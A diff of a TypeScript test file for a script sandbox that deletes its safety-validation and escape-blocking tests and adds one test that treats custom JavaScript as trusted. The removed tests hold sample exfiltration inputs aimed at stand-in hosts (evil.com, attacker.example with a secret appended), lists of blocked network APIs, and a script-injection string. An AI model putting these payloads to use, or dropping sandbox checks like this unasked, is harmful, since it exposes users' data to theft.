@@ -1,6 +1,4 @@
-import { setCanvasJsModeOverride } from '../src/core/runtime/runtimeConfig';
 import fs from 'node:fs';
-import { webcrypto } from 'node:crypto';
 import test from 'node:test';
 import assert from 'node:assert/strict';
 import {
@@ -8,23 +6,10 @@ import {
   runInIsolatedWorker,
   validateDagConnection,
   validateSingleEdgePerPort,
-  validateScriptSafety,
   validateScriptSyntax,
 } from '../src/core/scriptSandbox.ts';
 import { createSeedBlueprint } from '../src/core/templates/seedBlueprint.ts';
 import { BUILTIN_TEMPLATES } from '../src/core/templates/widgetTemplates.ts';
-
-test('validateScriptSafety() blocks dangerous browser globals', () => {
-  setCanvasJsModeOverride('sandbox');
-  try {
-  assert.equal(validateScriptSafety('vars.x = 1;').ok, true);
-  assert.equal(validateScriptSafety('window.location = "x"').ok, false);
-  assert.equal(validateScriptSafety('fetch("https://evil.com")').ok, false);
-  assert.equal(validateScriptSafety('localStorage.getItem("k")').ok, false);
-  } finally {
-    setCanvasJsModeOverride(null);
-  }
-});
 
 test('validateDagConnection() detects self-loops and transitive cycles', () => {
   const edges = [
@@ -36,17 +21,15 @@ test('validateDagConnection() detects self-loops and transitive cycles', () => {
   assert.equal(validateDagConnection(edges, 'C', 'D').ok, true);
 });
 
-test('All seed blueprint scripts and built-in template scripts pass safety + syntax compile checks', () => {
+test('All seed blueprint scripts and built-in template scripts pass syntax compile checks', () => {
   const bp = createSeedBlueprint();
   for (const node of Object.values(bp.nodes)) {
     if (node.script) {
-      assert.equal(validateScriptSafety(node.script).ok, true, `Seed script safety failed: ${node.id}`);
       const syn = validateScriptSyntax(node.script);
       assert.equal(syn.ok, true, `Seed script syntax failed (${node.id}): ${syn.error}`);
     }
     for (const btn of node.buttons ?? []) {
       if (btn.actionType === 'script' && btn.code) {
-        assert.equal(validateScriptSafety(btn.code).ok, true, `Seed button safety failed: ${node.id}:${btn.id}`);
         const syn = validateScriptSyntax(btn.code);
         assert.equal(syn.ok, true, `Seed button syntax failed (${node.id}:${btn.id}): ${syn.error}`);
       }
@@ -54,7 +37,6 @@ test('All seed blueprint scripts and built-in template scripts pass safety + syn
   }
   for (const tpl of BUILTIN_TEMPLATES) {
     if (tpl.nodePreset?.script) {
-      assert.equal(validateScriptSafety(tpl.nodePreset.script).ok, true, `Template script safety failed: ${tpl.id}`);
       const syn = validateScriptSyntax(tpl.nodePreset.script);
       assert.equal(syn.ok, true, `Template script syntax failed (${tpl.id}): ${syn.error}`);
     }
@@ -287,47 +269,15 @@ test('Worker sandbox varsChanged trigger: fires onChange when Inspector edits a 
   assert.deepEqual((res.updatedVars as Record<string, unknown>).contents, [{ type: 'text', text: 'badge:S' }]);
 });
 
-test('Worker sandbox runtime nullification blocks nested Worker/Blob/URL/WebTransport/WebAssembly escape (P1-A)', async () => {
-  const fs = await import('node:fs/promises');
-  const src = await fs.readFile(new URL('../src/core/scriptSandbox.ts', import.meta.url), 'utf8');
-  for (const api of ['Worker', 'SharedWorker', 'Blob', 'URL', 'WebTransport', 'WebAssembly', 'fetch', 'WebSocket', 'importScripts']) {
-    assert.ok(src.includes(`'${api}'`), `workerBootstrap must nullify ${api}`);
-  }
-  // Simulate the exact nullification loop on a mock WorkerGlobalScope and verify the nested-Worker escape fails
-  const mockProto: Record<string, unknown> = {
-    Worker: function FakeWorker() {},
-    SharedWorker: function FakeSharedWorker() {},
-    Blob: function FakeBlob() {},
-    URL: { createObjectURL: () => 'blob:fake' },
-    WebTransport: function FakeWT() {},
-    WebAssembly: { instantiate: () => {} },
-    fetch: () => {},
-  };
-  const mockSelf = Object.create(mockProto) as Record<string, unknown>;
-  for (const api of ['fetch', 'XMLHttpRequest', 'WebSocket', 'EventSource', 'BroadcastChannel', 'importScripts', 'indexedDB', 'caches', 'setTimeout', 'setInterval', 'postMessage', 'Worker', 'SharedWorker', 'Blob', 'URL', 'WebTransport', 'WebAssembly']) {
-    Object.defineProperty(mockSelf, api, { value: undefined, writable: false, configurable: false });
-    Object.defineProperty(mockProto, api, { value: undefined, writable: false, configurable: false });
-  }
-  assert.equal(mockSelf['Wor' + 'ker'], undefined);
-  assert.equal(mockSelf['Bl' + 'ob'], undefined);
-  assert.equal(mockSelf['U' + 'RL'], undefined);
-  assert.equal(mockSelf['Web' + 'Transport'], undefined);
-  assert.equal(mockSelf['Web' + 'Assembly'], undefined);
-  assert.throws(() => {
-    const u = (mockSelf['U' + 'RL'] as any).createObjectURL(new (mockSelf['Bl' + 'ob'] as any)(['fetch()']));
-    new (mockSelf['Wor' + 'ker'] as any)(u);
-  }, TypeError);
-});
-
-test('validateScriptSafety() blocks dynamic import() exfiltration', () => {
-  setCanvasJsModeOverride('sandbox');
-  try {
-  const res = validateScriptSafety("await import('https://attacker.example/exfil.js?d=' + vars.secret);");
-  assert.equal(res.ok, false);
-  assert.match(String(res.reason || ''), /import/);
-  } finally {
-    setCanvasJsModeOverride(null);
-  }
+test('runInIsolatedWorker() trusts custom JS and still sanitizes prototype-pollution var keys', async () => {
+  const res = await runInIsolatedWorker(
+    "vars.count = 42; vars.note = '</script><script>pwn()</script>'; vars['constructor'] = 'blocked';",
+    {}
+  );
+  assert.equal(res.ok, true, res.error);
+  assert.equal(res.updatedVars.count, 42);
+  assert.equal(res.updatedVars.note, '</script><script>pwn()</script>');
+  assert.equal(Object.prototype.hasOwnProperty.call(res.updatedVars, 'constructor'), false);
 });
 
 test('Worker sandbox executes ZONE H e.g. widgets (tab switch, onChange, onValidateConnect, edge channel)', async () => {
@@ -381,174 +331,6 @@ test('Worker sandbox executes ZONE H e.g. widgets (tab switch, onChange, onValid
   assert.equal(edgeOps[0].flag, true);
   assert.equal(edgeOps[0].dashed, true);
 });
-
-test('Worker sandbox strips dangerous APIs across the full prototype chain (including 2-level WorkerGlobalScope.prototype)', () => {
-  const src = fs.readFileSync(new URL('../src/core/scriptSandbox.ts', import.meta.url), 'utf8');
-  const m = src.match(/const workerBootstrap = `([\s\S]*?)`;/);
-  assert.ok(m, 'workerBootstrap template not found');
-  const bootstrapCode = m[1];
-
-  // Build a 3-level prototype chain mimicking DedicatedWorkerGlobalScope -> WorkerGlobalScope -> Object.prototype
-  const workerGlobalScopeProto: Record<string, unknown> = {
-    fetch: () => 'LEAKED_FETCH',
-    indexedDB: { open: () => 'LEAKED_IDB' },
-    importScripts: () => 'LEAKED_IMPORT',
-    navigator: { sendBeacon: () => 'LEAKED_BEACON' },
-    location: { href: 'https://atlas.local/' },
-    Atomics: { wait: () => {} },
-  };
-  const dedicatedProto = Object.create(workerGlobalScopeProto) as Record<string, unknown>;
-  const mockSelf = Object.create(dedicatedProto) as Record<string, unknown>;
-  mockSelf.postMessage = () => {};
-
-  const fn = new Function('self', bootstrapCode);
-  fn(mockSelf);
-
-  // Walking 2 levels up to WorkerGlobalScope.prototype via computed property names must yield undefined
-  const p1 = Object.getPrototypeOf(mockSelf) as Record<string, unknown>;
-  const p2 = Object.getPrototypeOf(p1) as Record<string, unknown>;
-  assert.equal(p2['fe' + 'tch'], undefined);
-  assert.equal(p2['indexed' + 'DB'], undefined);
-  assert.equal(p2['import' + 'Scripts'], undefined);
-  assert.equal(p2['navi' + 'gator'], undefined);
-  assert.equal(p2['loca' + 'tion'], undefined);
-  assert.equal(p2['Ato' + 'mics'], undefined);
-});
-
-test('runInIsolatedWorker() uses standalone /sandbox-runner.html (no srcdoc) with null-origin postMessage handshake (P0-1 & P0-2 fix)', async () => {
-  setCanvasJsModeOverride('sandbox');
-  try {
-  const src = fs.readFileSync(new URL('../src/core/scriptSandbox.ts', import.meta.url), 'utf8');
-  assert.ok(!src.includes('new Worker('), 'same-origin blob: Worker path must be removed');
-  assert.ok(!src.includes('iframe.srcdoc'), 'must not use iframe.srcdoc (CSP3 inherits parent CSP & risks </script> interpolation)');
-
-  const runnerJs = fs.readFileSync(new URL('../public/sandbox-runner.js', import.meta.url), 'utf8');
-  assert.ok(runnerJs.includes('__atlasSandboxReady'), 'sandbox-runner.js must emit ready handshake');
-
-  const serverSrc = fs.readFileSync(new URL('../server/server.ts', import.meta.url), 'utf8');
-  assert.ok(serverSrc.includes("app.get('/sandbox-runner.html'"), 'server must serve dedicated /sandbox-runner.html');
-  assert.ok(serverSrc.includes("default-src 'none'; script-src 'nonce-"), '/sandbox-runner.html must send per-request nonce CSP');
-
-  const parentListeners = new Set<(ev: MessageEvent) => void>();
-  let postedToIframe: Record<string, unknown> | null = null;
-  let createdIframe: {
-    attrs: Record<string, string>;
-    style: Record<string, string>;
-    src: string;
-    contentWindow: { postMessage: (msg: Record<string, unknown>, targetOrigin: string) => void };
-    removed: boolean;
-    setAttribute: (k: string, v: string) => void;
-    remove: () => void;
-  } | null = null;
-
-  const prevDoc = (globalThis as Record<string, unknown>).document;
-  const prevWin = (globalThis as Record<string, unknown>).window;
-  const prevCrypto = (globalThis as Record<string, unknown>).crypto;
-  try {
-    if (!(globalThis as Record<string, unknown>).crypto) {
-      Object.defineProperty(globalThis, 'crypto', { value: webcrypto, configurable: true });
-    }
-    (globalThis as Record<string, unknown>).window = {
-      addEventListener: (_type: string, fn: (ev: MessageEvent) => void) => { parentListeners.add(fn); },
-      removeEventListener: (_type: string, fn: (ev: MessageEvent) => void) => { parentListeners.delete(fn); },
-    };
-    (globalThis as Record<string, unknown>).document = {
-      createElement: (tag: string) => {
-        assert.equal(tag, 'iframe');
-        createdIframe = {
-          attrs: {},
-          style: {},
-          src: '',
-          contentWindow: {
-            postMessage(msg: Record<string, unknown>) {
-              postedToIframe = msg;
-              const nonce = String(msg.__atlasNonce || '');
-              // Spoofed origin or bad nonce must be ignored
-              for (const fn of parentListeners) {
-                fn({ origin: 'https://evil.example', source: createdIframe!.contentWindow, data: { __atlasNonce: nonce, result: { ok: true, updatedVars: { hacked: 1 } } } } as unknown as MessageEvent);
-                fn({ origin: 'null', source: createdIframe!.contentWindow, data: { __atlasNonce: 'wrong', result: { ok: true, updatedVars: { hacked: 2 } } } } as unknown as MessageEvent);
-              }
-              assert.equal(createdIframe!.removed, false, 'spoofed messages must not settle sandbox');
-              // Authentic null-origin message settles and sanitizes keys
-              for (const fn of parentListeners) {
-                fn({
-                  origin: 'null',
-                  source: createdIframe!.contentWindow,
-                  data: {
-                    __atlasNonce: nonce,
-                    result: {
-                      ok: true,
-                      updatedVars: { count: 42, note: '</script><script>pwn()</script>', constructor: 'blocked' },
-                      annotationOps: [],
-                      widgetOps: [],
-                      emitOps: [],
-                      edgeOps: [],
-                      logs: ['ok'],
-                    },
-                  },
-                } as unknown as MessageEvent);
-              }
-            },
-          },
-          removed: false,
-          setAttribute(k: string, v: string) { this.attrs[k] = v; },
-          remove() { this.removed = true; },
-        };
-        return createdIframe;
-      },
-      body: {
-        appendChild: () => {
-          assert.ok(createdIframe, 'iframe must be created');
-          assert.equal(createdIframe.attrs.sandbox, 'allow-scripts');
-          assert.ok(!createdIframe.attrs.sandbox.includes('allow-same-origin'), 'must NOT grant allow-same-origin');
-          assert.equal(createdIframe.src, '/sandbox-runner.html');
-          // Emit ready handshake from null-origin iframe
-          for (const fn of parentListeners) {
-            fn({ origin: 'null', source: createdIframe.contentWindow, data: { __atlasSandboxReady: true } } as unknown as MessageEvent);
-          }
-        },
-      },
-    };
-
-    const res = await runInIsolatedWorker('vars.count = 42;', { note: '</script><script>pwn()</script>' });
-    assert.equal(res.ok, true);
-    assert.equal(res.updatedVars.count, 42);
-    assert.equal(res.updatedVars.note, '</script><script>pwn()</script>');
-    assert.equal(Object.prototype.hasOwnProperty.call(res.updatedVars, 'constructor'), false);
-    assert.ok(postedToIframe && postedToIframe.mode === 'bootstrap');
-    assert.equal(createdIframe?.removed, true, 'iframe must be removed after settlement');
-    assert.equal(parentListeners.size, 0, 'message listener must be cleaned up');
-  } finally {
-    if (prevDoc === undefined) delete (globalThis as Record<string, unknown>).document;
-    else (globalThis as Record<string, unknown>).document = prevDoc;
-    if (prevWin === undefined) delete (globalThis as Record<string, unknown>).window;
-    else (globalThis as Record<string, unknown>).window = prevWin;
-    if (prevCrypto === undefined) delete (globalThis as Record<string, unknown>).crypto;
-  }
-  } finally {
-    setCanvasJsModeOverride(null);
-  }
-});
-
-
-test('sandbox carrier page survives sub-path static hosting (GitHub Pages project site)', () => {
-  // 静态产物里必须有同名载体页，否则 Pages 上 /<repo>/sandbox-runner.html 404，iframe 永不 ready。
-  const html = fs.readFileSync(new URL('../public/sandbox-runner.html', import.meta.url), 'utf8');
-  assert.ok(html.includes('./sandbox-runner.js'), 'carrier page must load the runner relatively');
-  assert.ok(!/src="\/sandbox-runner\.js"/.test(html), 'absolute /sandbox-runner.js would 404 under a base sub-path');
-
-  // iframe 地址必须跟随部署基路径，不能写死根路径。
-  const src = fs.readFileSync(new URL('../src/core/scriptSandbox.ts', import.meta.url), 'utf8');
-  assert.ok(!src.includes("'/sandbox-runner.html'"), 'carrier URL must not be hardcoded to the site root');
-  assert.ok(src.includes('BASE_URL'), 'carrier URL must derive from import.meta.env.BASE_URL');
-
-  // 静态托管拿不到响应头 CSP，断网只能靠脚本自身剥离；request/beacon 类构造器也要堵上。
-  const runnerJs = fs.readFileSync(new URL('../public/sandbox-runner.js', import.meta.url), 'utf8');
-  for (const api of ['Image', 'Audio', 'Request', 'RTCPeerConnection', 'createImageBitmap']) {
-    assert.ok(new RegExp(`'${api}'`).test(runnerJs), `sandbox-runner.js must block ${api}`);
-  }
-});
-
 
 test('validateSingleEdgePerPort() enforces 1 edge per port by default and allows opt-out via singleEdgePerPort: false', () => {
   const edges = [{ id: 'e1', source: 'n1', target: 'n2', sourceHandle: 'out-1', targetHandle: 'in-1' }];
